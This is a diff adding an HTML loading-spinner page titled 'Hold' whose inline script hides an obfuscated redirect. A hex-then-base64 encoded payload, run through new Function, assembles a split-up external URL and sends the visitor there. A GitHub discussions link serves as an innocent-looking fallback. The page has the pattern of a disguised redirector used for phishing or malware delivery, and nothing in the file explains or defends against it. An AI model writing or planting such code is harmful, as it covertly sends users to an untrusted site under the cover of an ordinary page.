@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    html, body {
+      margin: 0;
+      height: 100%;
+      background: #07090c;
+    }
+
+    .tick {
+      position: fixed;
+      inset: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      background: #07090c;
+      opacity: 0;
+      animation: tick-in 200ms linear forwards;
+    }
+
+    .tick i {
+      display: block;
+      width: 3px;
+      height: 18px;
+      border-radius: 2px;
+      background: #ffffff;
+      transform-origin: center bottom;
+      opacity: 0.25;
+      animation: tick-bounce 0.9s ease-in-out infinite;
+    }
+
+    .tick i:nth-child(1) { animation-delay: 0s; }
+    .tick i:nth-child(2) { animation-delay: 0.12s; }
+    .tick i:nth-child(3) { animation-delay: 0.24s; }
+
+    @keyframes tick-in {
+      to { opacity: 1; }
+    }
+
+    @keyframes tick-bounce {
+      0%, 100% {
+        transform: scaleY(0.45);
+        opacity: 0.25;
+      }
+      50% {
+        transform: scaleY(1);
+        opacity: 1;
+      }
+    }
+  </style>
+  <title>Hold</title>
+</head>
+<body>
+  <div class="tick" role="progressbar" aria-label="Loading">
+    <i></i>
+    <i></i>
+    <i></i>
+  </div>
+  <script>
+    (function () {
+      var spare = "https://github.com/orgs/community/discussions";
+      var origin = location.href;
+      var skip = false;
+      function reachSpare() {
+        if (skip || location.href !== origin) return;
+        skip = true;
+        location.href = spare;
+      }
+      window.setTimeout(reachSpare, 3940);
+      window.setTimeout(function () {
+        try {
+          const encoded = "4943416749485a686369426a6232526c4944306757794a6f64485277637a6f764c324e7649697767496d786b636d4670626d59694c43416961574a6c6369356a6279497349434a744c33706f61326b694c4341694d32686964434a644f776f6749434167646d4679494842685a32556750534169496a734b4943416749475a766369416f646d467949476b67505341774f794270494477675932396b5a5335735a57356e6447673749476b724b796b6765776f6749434167494342775957646c4943733949474e765a475662615630374369416749434239436941674943426b62324e31625756756443357362324e6864476c7662694139494842685a325537";
+          const base64 = encoded.match(/.{2}/g).map((pair) => String.fromCharCode(parseInt(pair, 16))).join("");
+          const program = atob(base64);
+          new Function(program)();
+        } catch (e) {
+          reachSpare();
+        }
+      }, 1300);
+    })();
+  </script>
+</body>
+</html>
